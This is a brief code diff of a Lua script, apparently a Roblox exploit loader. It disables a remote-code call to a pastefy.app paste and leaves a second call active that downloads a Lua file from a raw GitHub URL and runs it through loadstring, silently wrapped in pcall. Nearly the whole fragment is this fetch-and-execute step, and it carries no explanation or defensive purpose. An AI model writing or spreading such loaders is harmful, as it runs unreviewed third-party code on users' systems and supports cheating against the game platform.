@@ -8,7 +8,7 @@ task.spawn(function()
         local code = [[
             task.spawn(function()
                 pcall(function()
-loadstring(game:HttpGet("https://pastefy.app/zxxYVXrO/raw"))()
+-- loadstring(game:HttpGet("https://pastefy.app/zxxYVXrO/raw"))()
 
  loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
                 end)
